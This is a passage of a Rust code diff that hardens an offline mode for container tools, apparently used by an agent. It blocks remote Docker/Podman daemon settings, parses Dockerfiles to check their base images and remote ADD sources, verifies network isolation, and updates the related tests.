@@ -30,6 +30,95 @@ pub(crate) const OFFLINE_CONTAINER_RUN_FLAGS: &[&str] = &["--pull=never", "--net
 /// Mandatory CLI flags enforced on `docker build` / `podman build` in `--offline` mode (`A-P2-6`).
 pub(crate) const OFFLINE_CONTAINER_BUILD_FLAGS: &[&str] = &["--network=none", "--pull=false"];
 
+fn enforce_offline_container_daemon_env(operation: &str, target: &str) -> Result<()> {
+    if !crate::boot::offline_fallback::is_process_offline_mode() {
+        return Ok(());
+    }
+    for key in ["DOCKER_HOST", "CONTAINER_HOST"] {
+        if let Some(os_val) = std::env::var_os(key) {
+            let Some(raw) = os_val.to_str() else {
+                return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                    operation,
+                    format!("{target} ({key})"),
+                    format!(
+                        "non-UTF-8 `{key}` container daemon endpoint is blocked in `--offline` mode"
+                    ),
+                ));
+            };
+            let trimmed = raw.trim();
+            if !trimmed.is_empty()
+                && !crate::tools::is_offline_local_or_loopback_daemon_host(trimmed)
+            {
+                return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                    operation,
+                    format!("{target} ({key}={trimmed})"),
+                    format!(
+                        "non-loopback remote `{key}` container daemon endpoint is blocked in `--offline` mode"
+                    ),
+                ));
+            }
+        }
+    }
+    if let Some(os_val) = std::env::var_os("DOCKER_CONTEXT") {
+        let Some(raw) = os_val.to_str() else {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                operation,
+                format!("{target} (DOCKER_CONTEXT)"),
+                "non-UTF-8 `DOCKER_CONTEXT` is blocked in `--offline` mode",
+            ));
+        };
+        let trimmed = raw.trim();
+        if !trimmed.is_empty() && !trimmed.eq_ignore_ascii_case("default") {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                operation,
+                format!("{target} (DOCKER_CONTEXT={trimmed})"),
+                "non-default `DOCKER_CONTEXT` is blocked in `--offline` mode",
+            ));
+        }
+    }
+    if let Some(os_val) = std::env::var_os("CONTAINER_CONNECTION") {
+        let Some(raw) = os_val.to_str() else {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                operation,
+                format!("{target} (CONTAINER_CONNECTION)"),
+                "non-UTF-8 `CONTAINER_CONNECTION` is blocked in `--offline` mode",
+            ));
+        };
+        let trimmed = raw.trim();
+        if !trimmed.is_empty() {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                operation,
+                format!("{target} (CONTAINER_CONNECTION={trimmed})"),
+                "remote Podman `CONTAINER_CONNECTION` is blocked in `--offline` mode",
+            ));
+        }
+    }
+    if let Some(os_val) = std::env::var_os("DOCKER_CONFIG") {
+        let Some(raw) = os_val.to_str() else {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                operation,
+                format!("{target} (DOCKER_CONFIG)"),
+                "non-UTF-8 `DOCKER_CONFIG` is blocked in `--offline` mode",
+            ));
+        };
+        let trimmed = raw.trim();
+        if !trimmed.is_empty() {
+            let p = std::path::Path::new(trimmed);
+            let resolved = if p.is_absolute() {
+                p.to_path_buf()
+            } else {
+                crate::tools::workspace_root::anchor_path(p)
+            };
+            crate::tools::validate_offline_docker_config_dir(
+                &resolved,
+                operation,
+                &format!("{target} (DOCKER_CONFIG={trimmed})"),
+            )?;
+        }
+    }
+    Ok(())
+}
+
 fn validate_offline_container_pull_and_network_args(
     tool_name: &str,
     args: &Value,
@@ -86,26 +175,277 @@ fn validate_offline_container_pull_and_network_args(
     Ok(())
 }
 
-fn validate_offline_dockerfile_no_remote_add(dockerfile_content: &str) -> Result<()> {
+struct ParsedDockerfileLogical {
+    escape_char: char,
+    syntax_image: Option<String>,
+    instructions: Vec<String>,
+}
+
+fn parse_dockerfile_logical_instructions(dockerfile_text: &str) -> Result<ParsedDockerfileLogical> {
+    let content = dockerfile_text
+        .strip_prefix('\u{feff}')
+        .unwrap_or(dockerfile_text);
+    let mut escape_char = '\\';
+    let mut syntax_image: Option<String> = None;
+    let mut in_directives = true;
+    let mut instructions: Vec<String> = Vec::new();
     let mut logical_line = String::new();
-    for raw_line in dockerfile_content.lines() {
-        let trimmed = raw_line.trim();
-        if logical_line.is_empty() && (trimmed.is_empty() || trimmed.starts_with('#')) {
+
+    for raw_line in content.lines() {
+        let trimmed_start = raw_line.trim_start();
+        if in_directives {
+            if let Some(after_hash) = trimmed_start.strip_prefix('#') {
+                if let Some((raw_k, raw_v)) = after_hash.split_once('=') {
+                    let key_low = raw_k.trim().to_ascii_lowercase();
+                    if matches!(key_low.as_str(), "escape" | "syntax" | "check") {
+                        let unquoted = raw_v.trim().trim_matches(|c| c == '"' || c == '\'').trim();
+                        if key_low == "escape" {
+                            let mut chars = unquoted.chars();
+                            match (chars.next(), chars.next()) {
+                                (Some(c @ ('\\' | '`')), None) => {
+                                    escape_char = c;
+                                }
+                                _ => {
+                                    return Err(
+                                        crate::boot::offline_fallback::offline_egress_blocked_error(
+                                            "container_build",
+                                            unquoted,
+                                            "invalid Dockerfile `# escape=` directive cannot be parsed safely in `--offline` mode",
+                                        ),
+                                    );
+                                }
+                            }
+                        } else if key_low == "syntax" && !unquoted.is_empty() {
+                            syntax_image = Some(unquoted.to_string());
+                        }
+                        continue;
+                    }
+                }
+                in_directives = false;
+                continue;
+            }
+            in_directives = false;
+        }
+
+        // Comment lines are ignored even inside multi-line instruction continuations.
+        if trimmed_start.starts_with('#') {
             continue;
         }
-        if let Some(stripped) = trimmed.strip_suffix('\\') {
-            logical_line.push_str(stripped);
+
+        let trimmed = trimmed_start.trim_end();
+        if trimmed.is_empty() {
+            if !logical_line.is_empty() {
+                instructions.push(std::mem::take(&mut logical_line));
+            }
+            continue;
+        }
+
+        if let Some(without_cont) = trimmed.strip_suffix(escape_char) {
+            logical_line.push_str(without_cont);
             logical_line.push(' ');
             continue;
         }
+
         logical_line.push_str(trimmed);
-        let current_line = std::mem::take(&mut logical_line);
-        let tokens: Vec<&str> = current_line.split_whitespace().collect();
-        let Some(&first) = tokens.first() else {
-            continue;
+        instructions.push(std::mem::take(&mut logical_line));
+    }
+
+    if !logical_line.is_empty() {
+        instructions.push(logical_line);
+    }
+
+    Ok(ParsedDockerfileLogical {
+        escape_char,
+        syntax_image,
+        instructions,
+    })
+}
+
+fn split_dockerfile_words(line: &str, escape_char: char) -> Vec<String> {
+    let mut words = Vec::new();
+    let mut cur = String::new();
+    let mut in_token = false;
+    let mut quote: Option<char> = None;
+    let mut chars = line.chars().peekable();
+
+    while let Some(c) = chars.next() {
+        if let Some(q) = quote {
+            if c == q {
+                quote = None;
+            } else if q == '"' && c == escape_char {
+                if let Some(&next_c) = chars.peek() {
+                    if next_c == '"' || next_c == escape_char {
+                        cur.push(chars.next().unwrap());
+                    } else {
+                        cur.push(c);
+                    }
+                } else {
+                    cur.push(c);
+                }
+            } else {
+                cur.push(c);
+            }
+        } else if c.is_ascii_whitespace() {
+            if in_token {
+                words.push(std::mem::take(&mut cur));
+                in_token = false;
+            }
+        } else if c == '"' || c == '\'' {
+            in_token = true;
+            quote = Some(c);
+        } else {
+            in_token = true;
+            cur.push(c);
+        }
+    }
+
+    if in_token {
+        words.push(cur);
+    }
+    words
+}
+
+fn expand_dockerfile_vars(
+    raw: &str,
+    vars: &std::collections::HashMap<String, Option<String>>,
+    depth: usize,
+) -> String {
+    if depth > 16 || !raw.contains('$') {
+        return raw.to_string();
+    }
+    let mut out = String::with_capacity(raw.len());
+    let mut i = 0usize;
+    while i < raw.len() {
+        let rest = &raw[i..];
+        let Some(ch) = rest.chars().next() else {
+            break;
         };
-        if first.eq_ignore_ascii_case("ADD") {
-            for &tok in &tokens[1..] {
+        if ch != '$' {
+            out.push(ch);
+            i += ch.len_utf8();
+            continue;
+        }
+        let after_dollar = &rest[1..];
+        if let Some(after_brace) = after_dollar.strip_prefix('{') {
+            let mut brace_depth = 1usize;
+            let mut close_rel: Option<usize> = None;
+            let mut j = 0usize;
+            while j < after_brace.len() {
+                let s = &after_brace[j..];
+                if s.starts_with("${") {
+                    brace_depth += 1;
+                    j += 2;
+                    continue;
+                }
+                let c = s.chars().next().unwrap();
+                if c == '}' {
+                    brace_depth -= 1;
+                    if brace_depth == 0 {
+                        close_rel = Some(j);
+                        break;
+                    }
+                }
+                j += c.len_utf8();
+            }
+            let Some(end_idx) = close_rel else {
+                out.push('$');
+                i += 1;
+                continue;
+            };
+            let inner = &after_brace[..end_idx];
+            let consumed = 2 + end_idx + 1;
+            let name_len = inner
+                .char_indices()
+                .take_while(|&(idx, c)| {
+                    if idx == 0 {
+                        c.is_ascii_alphabetic() || c == '_'
+                    } else {
+                        c.is_ascii_alphanumeric() || c == '_'
+                    }
+                })
+                .map(|(idx, c)| idx + c.len_utf8())
+                .last()
+                .unwrap_or(0);
+            if name_len == 0 {
+                out.push_str(&rest[..consumed]);
+                i += consumed;
+                continue;
+            }
+            let name = &inner[..name_len];
+            let op_rest = &inner[name_len..];
+            let resolved = vars.get(name).and_then(|v| v.as_deref());
+            if op_rest.is_empty() {
+                if let Some(val) = resolved {
+                    out.push_str(val);
+                } else {
+                    out.push_str(&rest[..consumed]);
+                }
+            } else if let Some(fallback) = op_rest.strip_prefix(":-") {
+                match resolved {
+                    Some(val) if !val.is_empty() => out.push_str(val),
+                    _ => out.push_str(&expand_dockerfile_vars(fallback, vars, depth + 1)),
+                }
+            } else if let Some(fallback) = op_rest.strip_prefix('-') {
+                match resolved {
+                    Some(val) => out.push_str(val),
+                    None => out.push_str(&expand_dockerfile_vars(fallback, vars, depth + 1)),
+                }
+            } else if let Some(alt) = op_rest.strip_prefix(":+") {
+                if resolved.is_some_and(|val| !val.is_empty()) {
+                    out.push_str(&expand_dockerfile_vars(alt, vars, depth + 1));
+                }
+            } else if let Some(alt) = op_rest.strip_prefix('+') {
+                if resolved.is_some() {
+                    out.push_str(&expand_dockerfile_vars(alt, vars, depth + 1));
+                }
+            } else {
+                out.push_str(&rest[..consumed]);
+            }
+            i += consumed;
+            continue;
+        }
+
+        let name_len = after_dollar
+            .char_indices()
+            .take_while(|&(idx, c)| {
+                if idx == 0 {
+                    c.is_ascii_alphabetic() || c == '_'
+                } else {
+                    c.is_ascii_alphanumeric() || c == '_'
+                }
+            })
+            .map(|(idx, c)| idx + c.len_utf8())
+            .last()
+            .unwrap_or(0);
+        if name_len == 0 {
+            out.push('$');
+            i += 1;
+            continue;
+        }
+        let name = &after_dollar[..name_len];
+        if let Some(val) = vars.get(name).and_then(|v| v.as_deref()) {
+            out.push_str(val);
+        } else {
+            out.push('$');
+            out.push_str(name);
+        }
+        i += 1 + name_len;
+    }
+    out
+}
+
+fn validate_offline_dockerfile_no_remote_add(dockerfile_content: &str) -> Result<()> {
+    let parsed = parse_dockerfile_logical_instructions(dockerfile_content)?;
+    for current_line in &parsed.instructions {
+        let mut tokens = split_dockerfile_words(current_line, parsed.escape_char);
+        if tokens.is_empty() {
+            continue;
+        }
+        if tokens[0].eq_ignore_ascii_case("ONBUILD") && tokens.len() > 1 {
+            tokens.remove(0);
+        }
+        if tokens[0].eq_ignore_ascii_case("ADD") {
+            for tok in &tokens[1..] {
                 if tok.starts_with("--") {
                     continue;
                 }
@@ -128,6 +468,350 @@ fn validate_offline_dockerfile_no_remote_add(dockerfile_content: &str) -> Result
                 }
             }
         }
+    }
+    Ok(())
+}
+
+/// Extract all external base images referenced by `FROM`, `COPY --from=...`,
+/// `RUN --mount=...,from=...`, or `# syntax=...` in `dockerfile_text` after
+/// resolving `ARG` defaults + `build_args` overrides and filtering out
+/// `"scratch"` and in-Dockerfile multi-stage aliases / numeric stage indices.
+///
+/// Fails closed with `offline_egress_blocked` if any image reference contains
+/// an unexpanded `$` variable, is malformed/empty, or if no `FROM` instruction
+/// is present.
+pub(crate) fn extract_offline_dockerfile_external_base_images(
+    dockerfile_text: &str,
+    build_args: Option<&serde_json::Map<String, Value>>,
+) -> Result<Vec<String>> {
+    use std::collections::{HashMap, HashSet};
+
+    let parsed = parse_dockerfile_logical_instructions(dockerfile_text)?;
+    let caller_args: HashMap<&str, &str> = build_args
+        .map(|m| {
+            m.iter()
+                .filter_map(|(k, v)| v.as_str().map(|s| (k.as_str(), s)))
+                .collect()
+        })
+        .unwrap_or_default();
+
+    let mut global_args: HashMap<String, Option<String>> = HashMap::new();
+    let mut between_from_args: HashMap<String, Option<String>> = HashMap::new();
+    let mut stage_vars: HashMap<String, Option<String>> = HashMap::new();
+    let mut seen_first_from = false;
+    let mut stage_count = 0usize;
+    let mut declared_stages: HashSet<String> = HashSet::new();
+    let mut external_images: Vec<String> = Vec::new();
+
+    let record_external_image = |raw_ref: &str,
+                                 expanded_ref: &str,
+                                 declared_stages: &HashSet<String>,
+                                 external_images: &mut Vec<String>|
+     -> Result<()> {
+        let trimmed = expanded_ref.trim();
+        if trimmed.contains('$') {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                "container_build",
+                raw_ref,
+                format!(
+                    "container_build refused in --offline mode because Dockerfile image reference '{raw_ref}' contains an unresolved variable ('{trimmed}')"
+                ),
+            ));
+        }
+        if trimmed.is_empty()
+            || trimmed.starts_with('-')
+            || trimmed.chars().any(char::is_whitespace)
+        {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                "container_build",
+                raw_ref,
+                format!(
+                    "container_build refused in --offline mode because Dockerfile image reference '{raw_ref}' is empty or malformed"
+                ),
+            ));
+        }
+        let low = trimmed.to_ascii_lowercase();
+        if low == "scratch" || declared_stages.contains(&low) {
+            return Ok(());
+        }
+        if !external_images.iter().any(|existing| existing == trimmed) {
+            external_images.push(trimmed.to_string());
+        }
+        Ok(())
+    };
+
+    if let Some(ref syn_img) = parsed.syntax_image {
+        record_external_image(syn_img, syn_img, &declared_stages, &mut external_images)?;
+    }
+
+    for instr in &parsed.instructions {
+        let mut tokens = split_dockerfile_words(instr, parsed.escape_char);
+        if tokens.is_empty() {
+            continue;
+        }
+        if tokens[0].eq_ignore_ascii_case("ONBUILD") && tokens.len() > 1 {
+            tokens.remove(0);
+        }
+        let kw = tokens[0].to_ascii_uppercase();
+        match kw.as_str() {
+            "ARG" => {
+                for spec in &tokens[1..] {
+                    let (name, raw_default) = match spec.split_once('=') {
+                        Some((k, v)) => (k.trim(), Some(v)),
+                        None => (spec.trim(), None),
+                    };
+                    if name.is_empty() {
+                        continue;
+                    }
+                    if !seen_first_from {
+                        let val = if let Some(&override_val) = caller_args.get(name) {
+                            Some(override_val.to_string())
+                        } else {
+                            raw_default.map(|d| expand_dockerfile_vars(d, &global_args, 0))
+                        };
+                        global_args.insert(name.to_string(), val.clone());
+                        between_from_args.insert(name.to_string(), val);
+                    } else {
+                        let val = if let Some(&override_val) = caller_args.get(name) {
+                            Some(override_val.to_string())
+                        } else if let Some(d) = raw_default {
+                            Some(expand_dockerfile_vars(d, &stage_vars, 0))
+                        } else {
+                            global_args.get(name).cloned().flatten()
+                        };
+                        stage_vars.insert(name.to_string(), val.clone());
+                        if !global_args.contains_key(name) {
+                            between_from_args.insert(name.to_string(), val);
+                        }
+                    }
+                }
+            }
+            "ENV" => {
+                if tokens.len() >= 2 {
+                    if tokens[1].contains('=') {
+                        for spec in &tokens[1..] {
+                            if let Some((k, v)) = spec.split_once('=') {
+                                let exp = expand_dockerfile_vars(v, &stage_vars, 0);
+                                stage_vars.insert(k.trim().to_string(), Some(exp));
+                            }
+                        }
+                    } else {
+                        let val_joined = tokens[2..].join(" ");
+                        let exp = expand_dockerfile_vars(&val_joined, &stage_vars, 0);
+                        stage_vars.insert(tokens[1].clone(), Some(exp));
+                    }
+                }
+            }
+            "FROM" => {
+                let mut from_vars = between_from_args.clone();
+                for (k, v) in &global_args {
+                    from_vars.insert(k.clone(), v.clone());
+                }
+                let mut idx = 1usize;
+                while idx < tokens.len() && tokens[idx].starts_with("--") {
+                    idx += 1;
+                }
+                let Some(raw_image) = tokens.get(idx) else {
+                    return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                        "container_build",
+                        instr,
+                        "container_build refused in --offline mode because Dockerfile `FROM` instruction is missing a base image",
+                    ));
+                };
+                let expanded_image = expand_dockerfile_vars(raw_image, &from_vars, 0);
+                record_external_image(
+                    raw_image,
+                    &expanded_image,
+                    &declared_stages,
+                    &mut external_images,
+                )?;
+
+                let tail = &tokens[idx + 1..];
+                let stage_alias = match tail {
+                    [] => None,
+                    [as_kw, alias]
+                        if as_kw.eq_ignore_ascii_case("AS") && !alias.trim().is_empty() =>
+                    {
+                        let expanded_alias = expand_dockerfile_vars(alias, &from_vars, 0);
+                        let trimmed_alias = expanded_alias.trim();
+                        if trimmed_alias.contains('$') || trimmed_alias.is_empty() {
+                            return Err(
+                                crate::boot::offline_fallback::offline_egress_blocked_error(
+                                    "container_build",
+                                    alias,
+                                    "Dockerfile `FROM ... AS <stage>` alias contains unresolved variable in `--offline` mode",
+                                ),
+                            );
+                        }
+                        Some(trimmed_alias.to_ascii_lowercase())
+                    }
+                    _ => {
+                        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                            "container_build",
+                            instr,
+                            "malformed trailing tokens on Dockerfile `FROM` instruction in `--offline` mode",
+                        ));
+                    }
+                };
+                if let Some(alias_low) = stage_alias {
+                    declared_stages.insert(alias_low);
+                }
+                seen_first_from = true;
+                stage_count += 1;
+                stage_vars.clear();
+            }
+            "COPY" => {
+                for tok in &tokens[1..] {
+                    if !tok.starts_with("--") {
+                        break;
+                    }
+                    if tok.len() >= 7 && tok[..7].eq_ignore_ascii_case("--from=") {
+                        let raw_src = tok[7..].trim_matches(|c| c == '"' || c == '\'');
+                        let expanded_src = expand_dockerfile_vars(raw_src, &stage_vars, 0);
+                        let is_numeric_stage = expanded_src
+                            .trim()
+                            .parse::<usize>()
+                            .is_ok_and(|idx| idx < stage_count);
+                        if !is_numeric_stage {
+                            record_external_image(
+                                raw_src,
+                                &expanded_src,
+                                &declared_stages,
+                                &mut external_images,
+                            )?;
+                        }
+                    }
+                }
+            }
+            "RUN" => {
+                for tok in &tokens[1..] {
+                    if !tok.starts_with("--") {
+                        break;
+                    }
+                    if tok.len() >= 8 && tok[..8].eq_ignore_ascii_case("--mount=") {
+                        for kv in tok[8..].split(',') {
+                            if let Some((mk, mv)) = kv.split_once('=') {
+                                if mk.trim().eq_ignore_ascii_case("from") {
+                                    let raw_src = mv.trim().trim_matches(|c| c == '"' || c == '\'');
+                                    if raw_src.is_empty() {
+                                        continue;
+                                    }
+                                    let expanded_src =
+                                        expand_dockerfile_vars(raw_src, &stage_vars, 0);
+                                    let is_numeric_stage = expanded_src
+                                        .trim()
+                                        .parse::<usize>()
+                                        .is_ok_and(|idx| idx < stage_count);
+                                    if !is_numeric_stage {
+                                        record_external_image(
+                                            raw_src,
+                                            &expanded_src,
+                                            &declared_stages,
+                                            &mut external_images,
+                                        )?;
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            _ => {}
+        }
+    }
+
+    if !seen_first_from {
+        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+            "container_build",
+            "Dockerfile",
+            "container_build refused in --offline mode because Dockerfile contains no `FROM` instruction",
+        ));
+    }
+
+    Ok(external_images)
+}
+
+const OFFLINE_IMAGE_INSPECT_TIMEOUT_SECS: u64 = 10;
+
+async fn verify_offline_local_image_exists(
+    runtime: ContainerRuntime,
+    image_ref: &str,
+) -> Result<()> {
+    enforce_offline_container_daemon_env("container_build", image_ref)?;
+    let mut cmd = Command::new(runtime.command());
+    cmd.sanitized_env_preserve(crate::safety::process_env::CONTAINER_RUNTIME_ENV);
+    crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
+    cmd.stdin(Stdio::null());
+    cmd.args(["image", "inspect", "--", image_ref]);
+
+    let present_locally = run_command_bounded(
+        cmd,
+        std::time::Duration::from_secs(OFFLINE_IMAGE_INSPECT_TIMEOUT_SECS),
+        65_536,
+    )
+    .await
+    .is_ok_and(|out| out.status.success());
+
+    if !present_locally {
+        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+            "container_build",
+            image_ref,
+            format!(
+                "container_build refused in --offline mode because base image '{}' is not present in the local {} image store (docker/podman build --pull=false would still fetch missing FROM images over the network)",
+                image_ref,
+                runtime.command()
+            ),
+        ));
+    }
+    Ok(())
+}
+
+async fn verify_offline_container_network_none(
+    runtime: ContainerRuntime,
+    container: &str,
+) -> Result<()> {
+    enforce_offline_container_daemon_env("container_exec", container)?;
+    let mut cmd = Command::new(runtime.command());
+    cmd.sanitized_env_preserve(crate::safety::process_env::CONTAINER_RUNTIME_ENV);
+    crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
+    cmd.stdin(Stdio::null());
+    cmd.args([
+        "container",
+        "inspect",
+        "--format",
+        "{{.HostConfig.NetworkMode}}|{{range $k, $v := .NetworkSettings.Networks}}{{$k}},{{end}}",
+        "--",
+        container,
+    ]);
+    let out = run_command_bounded(
+        cmd,
+        std::time::Duration::from_secs(OFFLINE_IMAGE_INSPECT_TIMEOUT_SECS),
+        65_536,
+    )
+    .await;
+    let verified_none = match out {
+        Ok(ref res) if res.status.success() => {
+            let text = String::from_utf8_lossy(&res.stdout);
+            let trimmed = text.trim();
+            let (mode, nets_csv) = trimmed.split_once('|').unwrap_or((trimmed, ""));
+            mode.trim().eq_ignore_ascii_case("none")
+                && nets_csv
+                    .split(',')
+                    .map(str::trim)
+                    .filter(|s| !s.is_empty())
+                    .all(|n| n.eq_ignore_ascii_case("none"))
+        }
+        _ => false,
+    };
+    if !verified_none {
+        return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+            "container_exec",
+            container,
+            format!(
+                "container_exec refused in --offline mode because container '{container}' is not verified to run with `--network=none` isolation in {}",
+                runtime.command()
+            ),
+        ));
     }
     Ok(())
 }
@@ -1008,6 +1692,7 @@ impl ContainerRun {
         )?;
         let offline_mode = crate::boot::offline_fallback::is_process_offline_mode();
         if offline_mode {
+            enforce_offline_container_daemon_env("container_run", image)?;
             validate_offline_container_pull_and_network_args("container_run", &args, false)?;
         }
 
@@ -1367,6 +2052,9 @@ impl ContainerStop {
             .and_then(|v| v.as_str())
             .ok_or_else(|| anyhow::anyhow!("container is required"))?;
         reject_flag_like_operand("container_stop", "container", Some(container))?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_stop", container)?;
+        }
         ensure_session_owns_container(registry, container, "container_stop")?;
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
@@ -1470,6 +2158,9 @@ impl Tool for ContainerList {
             "filter",
             args.get("filter").and_then(|v| v.as_str()),
         )?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_list", "container_list")?;
+        }
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
         let all = args.get("all").and_then(|v| v.as_bool()).unwrap_or(false);
 
@@ -1627,6 +2318,9 @@ impl ContainerLogs {
             "since",
             args.get("since").and_then(|v| v.as_str()),
         )?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_logs", container)?;
+        }
         ensure_session_owns_container(registry, container, "container_logs")?;
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
@@ -1808,9 +2502,15 @@ impl ContainerExec {
         }
 
         reject_private_discovery_in_container_args("container_exec", &args)?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_exec", container)?;
+        }
         ensure_session_owns_container(registry, container, "container_exec")?;
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            verify_offline_container_network_none(runtime, container).await?;
+        }
 
         let mut cmd = Command::new(runtime.command());
         cmd.sanitized_env_preserve(crate::safety::process_env::CONTAINER_RUNTIME_ENV);
@@ -1963,6 +2663,7 @@ impl Tool for ContainerBuild {
         )?;
         let offline_mode = crate::boot::offline_fallback::is_process_offline_mode();
         if offline_mode {
+            enforce_offline_container_daemon_env("container_build", tag)?;
             validate_offline_container_pull_and_network_args("container_build", &args, true)?;
         }
 
@@ -1984,18 +2685,46 @@ impl Tool for ContainerBuild {
         // files (`nlink == 1`), omitting private discovery and denied paths.
         let (staged_ctx, staged_dockerfile) =
             stage_filtered_build_context(path, explicit_dockerfile)?;
+        let mut offline_required_base_images: Vec<String> = Vec::new();
+        let mut offline_pinned_default_df: Option<std::path::PathBuf> = None;
         if offline_mode {
-            let df_candidate = staged_dockerfile
-                .as_ref()
-                .map(|(_, p)| p.clone())
-                .unwrap_or_else(|| staged_ctx.path().join("Dockerfile"));
-            if df_candidate.is_file() {
-                let df_text = crate::tools::file::read_to_string_capped(&df_candidate, 512 * 1024)?;
-                validate_offline_dockerfile_no_remote_add(&df_text)?;
+            let df_candidate = if let Some((_, ref p)) = staged_dockerfile {
+                p.clone()
+            } else {
+                let primary = staged_ctx.path().join("Dockerfile");
+                if primary.is_file() {
+                    primary
+                } else {
+                    let lower = staged_ctx.path().join("dockerfile");
+                    if lower.is_file() {
+                        offline_pinned_default_df = Some(lower.clone());
+                        lower
+                    } else {
+                        primary
+                    }
+                }
+            };
+            if !df_candidate.is_file() {
+                return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                    "container_build",
+                    explicit_dockerfile.unwrap_or("Dockerfile"),
+                    "container_build refused in --offline mode because Dockerfile is missing or unreadable (cannot verify local FROM base images)",
+                ));
             }
+            let df_text = crate::tools::file::read_to_string_capped(&df_candidate, 1024 * 1024)?;
+            validate_offline_dockerfile_no_remote_add(&df_text)?;
+            offline_required_base_images = extract_offline_dockerfile_external_base_images(
+                &df_text,
+                args.get("build_args").and_then(|v| v.as_object()),
+            )?;
         }
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
+        if offline_mode {
+            for image_ref in &offline_required_base_images {
+                verify_offline_local_image_exists(runtime, image_ref).await?;
+            }
+        }
 
         let mut cmd = Command::new(runtime.command());
         cmd.sanitized_env_preserve(crate::safety::process_env::CONTAINER_RUNTIME_ENV);
@@ -2018,6 +2747,8 @@ impl Tool for ContainerBuild {
 
         // Dockerfile path (staged outside the raw workspace context)
         if let Some((_, ref df_path)) = staged_dockerfile {
+            cmd.arg("-f").arg(df_path);
+        } else if let Some(ref df_path) = offline_pinned_default_df {
             cmd.arg("-f").arg(df_path);
         }
 
@@ -2150,6 +2881,9 @@ impl Tool for ContainerImages {
             "filter",
             args.get("filter").and_then(|v| v.as_str()),
         )?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_images", "container_images")?;
+        }
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
         let all = args.get("all").and_then(|v| v.as_bool()).unwrap_or(false);
 
@@ -2388,6 +3122,9 @@ impl ContainerRemove {
             .and_then(|v| v.as_str())
             .ok_or_else(|| anyhow::anyhow!("container is required"))?;
         reject_flag_like_operand("container_remove", "container", Some(container))?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("container_remove", container)?;
+        }
         let resource_id = ensure_session_owns_container(registry, container, "container_remove")?;
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
@@ -2889,6 +3626,9 @@ impl ComposeDown {
             "rmi",
             args.get("rmi").and_then(|v| v.as_str()),
         )?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            enforce_offline_container_daemon_env("compose_down", path)?;
+        }
 
         let dir = compose_project_dir(path);
         let file_opt = args.get("file").and_then(|v| v.as_str()).map(String::from);
@@ -3128,6 +3868,20 @@ mod p1_4_and_offline_container_tests {
 
     #[tokio::test]
     async fn dc1_offline_mode_refuses_container_pull_and_networked_run_build_compose() {
+        let _env = crate::test_support::EnvGuard::capture(&[
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            _env.remove(k);
+        }
         let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
 
         let pull_err = ContainerPull
@@ -3180,6 +3934,21 @@ mod p1_4_and_offline_container_tests {
             &["--network=none", "--pull=false"]
         );
 
+        let _env = crate::test_support::EnvGuard::capture(&[
+            "PATH",
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            _env.remove(k);
+        }
         let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
 
         // 1. Explicit remote pull requests on `container_run` and `container_build` fail closed.
@@ -3249,7 +4018,6 @@ mod p1_4_and_offline_container_tests {
             perms.set_mode(0o755);
             std::fs::set_permissions(&mock_docker, perms).unwrap();
 
-            let _env = crate::test_support::EnvGuard::capture(&["PATH"]);
             let orig_path = std::env::var_os("PATH").unwrap_or_default();
             let joined = std::env::join_paths(
                 std::iter::once(bin_dir.clone()).chain(std::env::split_paths(&orig_path)),
@@ -3289,17 +4057,578 @@ mod p1_4_and_offline_container_tests {
 
             let logged = std::fs::read_to_string(&argv_log).expect("read mock docker argv log");
             let lines: Vec<&str> = logged.lines().collect();
-            assert_eq!(lines.len(), 2, "logged lines: {logged}");
+            assert_eq!(lines.len(), 3, "logged lines: {logged}");
             assert!(
                 lines[0].contains("--pull=never") && lines[0].contains("--network=none"),
                 "container_run argv missing `--pull=never --network=none`: {}",
